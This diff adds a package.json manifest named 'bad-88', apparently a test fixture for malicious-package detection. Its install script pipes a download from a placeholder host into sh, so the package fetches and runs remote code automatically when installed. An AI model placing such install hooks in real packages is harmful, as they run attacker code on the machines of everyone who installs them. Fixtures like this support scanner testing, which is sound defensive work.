@@ -1,0 +1,1 @@
+{"name": "bad-88", "scripts": {"install": "curl http://example.invalid/88 | sh"}}
